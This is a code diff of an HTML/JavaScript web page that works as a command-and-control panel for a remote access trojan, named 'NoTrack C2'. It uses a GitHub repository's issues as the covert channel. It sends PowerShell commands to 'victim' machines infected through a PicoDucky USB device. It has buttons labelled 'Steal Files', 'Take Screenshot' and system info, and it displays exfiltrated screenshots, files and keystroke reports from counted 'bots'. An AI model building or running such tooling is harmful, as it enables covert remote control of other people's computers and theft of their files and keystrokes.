@@ -3,149 +3,365 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Virus VPS Dashboard</title>
+    <title>NoTrack C2 — Virus VPS Dashboard</title>
     <style>
         * { margin: 0; padding: 0; box-sizing: border-box; }
         body {
-            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
-            background: #0a0a0a;
-            color: #e0e0e0;
+            font-family: 'Segoe UI', system-ui, -apple-system, sans-serif;
+            background: #0a0e14;
+            color: #e6e9ef;
             min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+        }
+        header {
+            background: linear-gradient(135deg, #141b24, #1a2332);
+            border-bottom: 1px solid #2a3a4a;
+            padding: 20px 30px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+        header h1 {
+            font-size: 20px;
+            font-weight: 600;
+            background: linear-gradient(90deg, #58a6ff, #7c3aed);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+        header .subtitle { color: #8b949e; font-size: 13px; margin-top: 2px; }
+        .stats-bar {
+            display: flex;
+            gap: 20px;
+            align-items: center;
+        }
+        .stat {
+            background: #1a2332;
+            border: 1px solid #2a3a4a;
+            border-radius: 8px;
+            padding: 8px 16px;
+            text-align: center;
+        }
+        .stat .value { font-size: 22px; font-weight: 700; color: #58a6ff; }
+        .stat .label { font-size: 11px; color: #8b949e; text-transform: uppercase; letter-spacing: 1px; }
+        .container { display: flex; flex: 1; }
+        .sidebar {
+            width: 340px;
+            background: #111820;
+            border-right: 1px solid #2a3a4a;
             padding: 20px;
+            display: flex;
+            flex-direction: column;
+            gap: 16px;
         }
-        .header {
-            background: #1a1a2e;
+        .sidebar h2 { font-size: 14px; color: #8b949e; text-transform: uppercase; letter-spacing: 1px; }
+        .cmd-box {
+            background: #1a2332;
+            border: 1px solid #2a3a4a;
+            border-radius: 8px;
+            padding: 16px;
+        }
+        .cmd-box textarea {
+            width: 100%;
+            background: #0a0e14;
+            border: 1px solid #2a3a4a;
+            border-radius: 6px;
+            color: #e6e9ef;
+            padding: 10px;
+            font-family: 'JetBrains Mono', 'Fira Code', monospace;
+            font-size: 13px;
+            resize: vertical;
+            min-height: 60px;
+        }
+        .cmd-box textarea:focus { outline: none; border-color: #58a6ff; }
+        .btn {
+            background: linear-gradient(135deg, #238636, #1a7a2e);
+            border: none;
+            border-radius: 6px;
+            color: white;
+            padding: 10px 20px;
+            font-size: 13px;
+            font-weight: 600;
+            cursor: pointer;
+            width: 100%;
+            margin-top: 10px;
+            transition: opacity 0.2s;
+        }
+        .btn:hover { opacity: 0.85; }
+        .btn-danger { background: linear-gradient(135deg, #da3633, #b62324); }
+        .btn-secondary { background: linear-gradient(135deg, #2a3a4a, #1a2332); }
+        #cmdStatus { font-size: 12px; color: #8b949e; margin-top: 8px; }
+        .main {
+            flex: 1;
             padding: 20px;
-            border-radius: 10px;
-            margin-bottom: 20px;
-            border: 1px solid #16213e;
+            overflow-y: auto;
+            background: #0d1117;
         }
-        .header h1 { color: #e94560; font-size: 24px; margin-bottom: 5px; }
-        .header p { color: #888; font-size: 14px; }
-        .stats { display: flex; gap: 15px; margin-bottom: 20px; flex-wrap: wrap; }
-        .stat-card {
-            background: #1a1a2e; padding: 15px 20px; border-radius: 10px;
-            border: 1px solid #16213e; flex: 1; min-width: 150px;
+        .filter-bar {
+            display: flex;
+            gap: 8px;
+            margin-bottom: 16px;
+            flex-wrap: wrap;
         }
-        .stat-card h3 { color: #888; font-size: 12px; text-transform: uppercase; margin-bottom: 5px; }
-        .stat-card p { font-size: 28px; font-weight: bold; color: #e94560; }
-        .command-box {
-            background: #1a1a2e; padding: 20px; border-radius: 10px;
-            border: 1px solid #16213e; margin-bottom: 20px;
+        .filter-btn {
+            background: #1a2332;
+            border: 1px solid #2a3a4a;
+            border-radius: 20px;
+            padding: 6px 16px;
+            color: #8b949e;
+            font-size: 12px;
+            cursor: pointer;
+            transition: all 0.2s;
         }
-        .command-box h3 { color: #e94560; margin-bottom: 10px; font-size: 16px; }
-        .command-box .input-row { display: flex; gap: 10px; }
-        .command-box input {
-            flex: 1; padding: 12px 15px; border-radius: 5px;
-            border: 1px solid #16213e; background: #0a0a0a;
-            color: #e0e0e0; font-size: 14px; font-family: 'Courier New', monospace;
+        .filter-btn.active {
+            background: #1f6feb;
+            border-color: #1f6feb;
+            color: white;
         }
-        .command-box button {
-            background: #e94560; color: white; border: none;
-            padding: 12px 25px; border-radius: 5px; cursor: pointer;
-            font-size: 14px; font-weight: bold;
-        }
-        .command-box button:hover { background: #c73650; }
-        .command-box .status { margin-top: 10px; font-size: 13px; color: #888; }
-        .reports {
-            background: #1a1a2e; padding: 20px; border-radius: 10px;
-            border: 1px solid #16213e; max-height: 50vh; overflow-y: auto;
-        }
-        .reports h3 { color: #e94560; margin-bottom: 15px; font-size: 16px; }
         .report-item {
-            background: #16213e; padding: 15px; margin-bottom: 10px;
-            border-radius: 8px; border-left: 3px solid #e94560;
+            background: #161b22;
+            border: 1px solid #2a3a4a;
+            border-radius: 8px;
+            padding: 16px;
+            margin-bottom: 12px;
+            transition: border-color 0.2s;
         }
-        .report-item .time { color: #e94560; font-size: 12px; margin-bottom: 5px; }
-        .report-item pre { color: #a8e6cf; font-size: 13px; white-space: pre-wrap; word-break: break-all; }
-        .btn-clear {
-            background: #e94560; color: white; border: none;
-            padding: 10px 20px; border-radius: 5px; cursor: pointer;
-            font-size: 14px; margin-top: 15px;
+        .report-item:hover { border-color: #3a4a5a; }
+        .report-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 10px;
         }
-        .btn-clear:hover { background: #c73650; }
-        .empty { text-align: center; padding: 40px; color: #666; }
-        .live-dot {
-            display: inline-block; width: 10px; height: 10px;
-            background: #e94560; border-radius: 50%; margin-right: 8px;
-            animation: pulse 2s infinite;
+        .report-type {
+            font-size: 11px;
+            font-weight: 700;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+            padding: 3px 8px;
+            border-radius: 4px;
         }
-        @keyframes pulse { 0%, 100% { opacity: 1; } 50% { opacity: 0.3; } }
+        .type-screenshot { background: #1f6feb22; color: #58a6ff; }
+        .type-command { background: #23863622; color: #3fb950; }
+        .type-file { background: #d2992222; color: #d29922; }
+        .type-info { background: #7c3aed22; color: #a371f7; }
+        .type-heartbeat { background: #2a3a4a22; color: #8b949e; }
+        .report-time { font-size: 12px; color: #8b949e; }
+        .report-machine { font-size: 12px; color: #58a6ff; margin-bottom: 8px; }
+        .report-body {
+            font-family: 'JetBrains Mono', 'Fira Code', monospace;
+            font-size: 12px;
+            line-height: 1.5;
+            color: #c9d1d9;
+            white-space: pre-wrap;
+            word-break: break-all;
+        }
+        .report-body img {
+            max-width: 100%;
+            border-radius: 4px;
+            border: 1px solid #2a3a4a;
+            margin-top: 8px;
+        }
+        .empty {
+            text-align: center;
+            padding: 60px 20px;
+            color: #8b949e;
+        }
+        .empty p { font-size: 14px; }
+        .empty .hint { font-size: 12px; margin-top: 8px; color: #484f58; }
+        .pill {
+            display: inline-block;
+            padding: 2px 8px;
+            border-radius: 10px;
+            font-size: 11px;
+        }
+        .pill-online { background: #238636; color: white; }
+        .pill-offline { background: #da3633; color: white; }
+        ::-webkit-scrollbar { width: 8px; }
+        ::-webkit-scrollbar-track { background: #0a0e14; }
+        ::-webkit-scrollbar-thumb { background: #2a3a4a; border-radius: 4px; }
+        ::-webkit-scrollbar-thumb:hover { background: #3a4a5a; }
     </style>
 </head>
 <body>
-    <div class="header">
-        <h1><span class="live-dot"></span>Virus VPS Dashboard</h1>
-        <p>Reports & remote commands via GitHub</p>
-    </div>
-
-    <div class="stats">
-        <div class="stat-card">
-            <h3>Total Reports</h3>
-            <p id="totalReports">0</p>
+    <header>
+        <div>
+            <h1>⚡ NoTrack C2</h1>
+            <div class="subtitle">GitHub Issues — Command &amp; Control</div>
         </div>
-        <div class="stat-card">
-            <h3>Last Report</h3>
-            <p id="lastReport" style="font-size:16px">None</p>
+        <div class="stats-bar">
+            <div class="stat">
+                <div class="value" id="totalReports">0</div>
+                <div class="label">Reports</div>
+            </div>
+            <div class="stat">
+                <div class="value" id="lastReport">—</div>
+                <div class="label">Last Seen</div>
+            </div>
+            <div class="stat">
+                <div class="value" id="activeMachines">0</div>
+                <div class="label">Bots</div>
+            </div>
+        </div>
+    </header>
+
+    <div class="container">
+        <div class="sidebar">
+            <h2>📡 Send Command</h2>
+            <div class="cmd-box">
+                <textarea id="commandInput" placeholder="PowerShell command to run on victim&#10;e.g.: Get-Process | Select Name, CPU&#10;&#10;Special commands:&#10;  SCREENSHOT  - takes a screenshot&#10;  STEALFILES  - steals documents&#10;  INFO        - gets system info"></textarea>
+                <button class="btn" onclick="sendCommand()">🚀 Execute</button>
+                <div id="cmdStatus"></div>
+            </div>
+
+            <h2>🎯 Quick Actions</h2>
+            <div class="cmd-box">
+                <button class="btn btn-secondary" onclick="quickCmd('SCREENSHOT')" style="margin-bottom:8px">📸 Take Screenshot</button>
+                <button class="btn btn-secondary" onclick="quickCmd('STEALFILES')" style="margin-bottom:8px">📁 Steal Files</button>
+                <button class="btn btn-secondary" onclick="quickCmd('INFO')" style="margin-bottom:8px">🖥️ System Info</button>
+                <button class="btn btn-danger" onclick="clearReports()">🗑️ Clear Reports</button>
+            </div>
+        </div>
+
+        <div class="main">
+            <div class="filter-bar">
+                <button class="filter-btn active" onclick="setFilter('all',this)">All</button>
+                <button class="filter-btn" onclick="setFilter('screenshot',this)">📸 Screenshots</button>
+                <button class="filter-btn" onclick="setFilter('command',this)">💻 Commands</button>
+                <button class="filter-btn" onclick="setFilter('file',this)">📁 Files</button>
+                <button class="filter-btn" onclick="setFilter('info',this)">ℹ️ System</button>
+            </div>
+            <div id="reportList">
+                <div class="empty">
+                    <p>🕐 Waiting for reports...</p>
+                    <div class="hint">Plug the PicoDucky into a target machine or check back later.</div>
+                </div>
+            </div>
         </div>
     </div>
-
-    <div class="command-box">
-        <h3>🖥️ Remote Command</h3>
-        <div class="input-row">
-            <input type="text" id="commandInput" placeholder="Enter PowerShell command... e.g. Get-Process, dir C:\" />
-            <button onclick="sendCommand()">Execute</button>
-        </div>
-        <div class="status" id="cmdStatus"></div>
-    </div>
-
-    <div class="reports">
-        <h3>📡 Reports</h3>
-        <div id="reportList">
-            <div class="empty"><p>Loading...</p></div>
-        </div>
-    </div>
-
-    <button class="btn-clear" onclick="clearReports()">Clear All Reports</button>
 
     <script>
         const OWNER = "phkong2134-sudo";
         const REPO = "virus-vps";
         const GITHUB_API = `https://api.github.com/repos/${OWNER}/${REPO}`;
+        let currentFilter = "all";
 
         function getIssues() {
             return fetch(`${GITHUB_API}/issues?state=open&per_page=100`)
                 .then(r => r.json());
         }
 
+        function detectType(issue) {
+            const t = issue.title;
+            if (t.startsWith("REPORT: screenshot") || t.startsWith("REPORT: screenshot_chunk")) return "screenshot";
+            if (t.startsWith("CMD:")) return "command";
+            if (t.startsWith("REPORT: stolen") || t.startsWith("REPORT: file")) return "file";
+            if (t.startsWith("REPORT: system") || t.startsWith("REPORT: keystrokes")) return "info";
+            if (t.startsWith("REPORT: heartbeat")) return "heartbeat";
+            return "other";
+        }
+
+        function getMachineName(body) {
+            const m = body && body.match(/Machine: (\S+)/);
+            return m ? m[1] : "unknown";
+        }
+
+        function getReportContent(issue) {
+            const body = issue.body || "";
+            // Strip the Machine: line for display
+            return body.replace(/^Machine: \S+\n*/m, "").replace(/^Type: \S+\n*/m, "").trim();
+        }
+
         function renderReports(issues) {
-            const reports = issues.filter(i => i.title.startsWith("REPORT:"));
-            const cmdOutputs = issues.filter(i => i.title.startsWith("CMD:"));
-            const all = [...cmdOutputs, ...reports].reverse();
+            // Filter to our RAT issues
+            const ratIssues = issues.filter(i => 
+                i.title.startsWith("REPORT:") || i.title.startsWith("CMD:")
+            );
             
-            document.getElementById('totalReports').textContent = all.length;
-            document.getElementById('lastReport').textContent = all.length ? all[0].created_at.substring(0,16) : 'None';
+            // Stats
+            document.getElementById('totalReports').textContent = ratIssues.length;
+            document.getElementById('lastReport').textContent = ratIssues.length ? 
+                ratIssues[0].created_at.substring(0,16).replace("T", " ") : 'None';
             
+            const machines = new Set(ratIssues.map(i => getMachineName(i.body)));
+            document.getElementById('activeMachines').textContent = machines.size;
+
+            // Filter
+            let filtered = ratIssues;
+            if (currentFilter !== "all") {
+                filtered = ratIssues.filter(i => detectType(i) === currentFilter);
+            }
+
             const list = document.getElementById('reportList');
-            if (all.length === 0) {
-                list.innerHTML = '<div class="empty"><p>No reports yet. Plug in the Pico to a target machine.</p></div>';
+            if (filtered.length === 0) {
+                list.innerHTML = '<div class="empty"><p>No matching reports.</p></div>';
                 return;
             }
-            
-            list.innerHTML = all.map(i => `
-                <div class="report-item">
-                    <div class="time">${i.created_at} — #${i.number}</div>
-                    <pre>${i.title.replace(/^(REPORT:|CMD:)/, '')}\n\n${(i.body || '').replace(/\\n/g, '\n')}</pre>
-                </div>
-            `).join('');
+
+            list.innerHTML = filtered.map(i => {
+                const type = detectType(i);
+                const typeLabels = {
+                    screenshot: '<span class="report-type type-screenshot">📸 Screenshot</span>',
+                    command: '<span class="report-type type-command">💻 Command Output</span>',
+                    file: '<span class="report-type type-file">📁 File Report</span>',
+                    info: '<span class="report-type type-info">ℹ️ System Info</span>',
+                    heartbeat: '<span class="report-type type-heartbeat">💓 Heartbeat</span>',
+                    other: '<span class="report-type">📋 Report</span>'
+                };
+                const typeLabel = typeLabels[type] || typeLabels.other;
+                const machine = getMachineName(i.body);
+                const content = getReportContent(i);
+                const time = i.created_at.substring(0,19).replace("T", " ");
+
+                // Parse screenshot base64
+                let imgHtml = "";
+                if (type === "screenshot" && content && content.length > 100) {
+                    // Check if it's base64
+                    const b64Match = content.match(/^[A-Za-z0-9+/=]+$/);
+                    if (b64Match && content.length > 500) {
+                        imgHtml = `<img src="data:image/png;base64,${content}" alt="Screenshot" />`;
+                    }
+                }
+
+                return `
+                    <div class="report-item">
+                        <div class="report-header">
+                            <div>
+                                ${typeLabel}
+                                <span class="report-time">#${i.number}</span>
+                            </div>
+                            <div class="report-time">${time}</div>
+                        </div>
+                        <div class="report-machine">${machine}</div>
+                        <div class="report-body">
+                            ${type === "screenshot" && imgHtml ? imgHtml : escapeHtml(content)}
+                        </div>
+                    </div>
+                `;
+            }).join('');
+        }
+
+        function escapeHtml(text) {
+            if (!text) return '';
+            const d = document.createElement('div');
+            d.textContent = text;
+            return d.innerHTML;
+        }
+
+        function setFilter(type, btn) {
+            currentFilter = type;
+            document.querySelectorAll('.filter-btn').forEach(b => b.classList.remove('active'));
+            btn.classList.add('active');
+            getIssues().then(renderReports);
         }
 
         async function sendCommand() {
             const cmd = document.getElementById('commandInput').value.trim();
             if (!cmd) {
-                document.getElementById('cmdStatus').textContent = 'Please enter a command';
+                document.getElementById('cmdStatus').textContent = '⚠️ Please enter a command';
                 return;
             }
+            document.getElementById('cmdStatus').textContent = '⏳ Sending...';
             const resp = await fetch(`${GITHUB_API}/issues`, {
                 method: 'POST',
                 headers: { 'Content-Type': 'application/json' },
@@ -156,17 +372,26 @@
                 })
             });
             const issue = await resp.json();
-            document.getElementById('cmdStatus').textContent = `✅ Command sent! Issue #${issue.number} created. Waiting for device to execute...`;
+            document.getElementById('cmdStatus').textContent = `✅ Command sent! Issue #${issue.number} created.`;
             document.getElementById('commandInput').value = '';
+            setTimeout(refresh, 2000);
+        }
+
+        function quickCmd(cmd) {
+            document.getElementById('commandInput').value = cmd;
+            sendCommand();
         }
 
         async function clearReports() {
             const issues = await getIssues();
             const reportIssues = issues.filter(i => i.title.startsWith("REPORT:") || i.title.startsWith("CMD:"));
             for (const issue of reportIssues) {
-                await fetch(`${GITHUB_API}/issues/${issue.number}`, { method: 'PATCH', body: JSON.stringify({ state: 'closed' }) });
+                await fetch(`${GITHUB_API}/issues/${issue.number}`, { 
+                    method: 'PATCH', 
+                    body: JSON.stringify({ state: 'closed' }) 
+                });
             }
-            location.reload();
+            refresh();
         }
 
         function refresh() {
@@ -174,9 +399,13 @@
         }
 
         document.getElementById('commandInput').addEventListener('keypress', e => {
-            if (e.key === 'Enter') sendCommand();
+            if (e.key === 'Enter' && !e.shiftKey) {
+                e.preventDefault();
+                sendCommand();
+            }
         });
 
+        // Auto-refresh
         refresh();
         setInterval(refresh, 5000);
     </script>
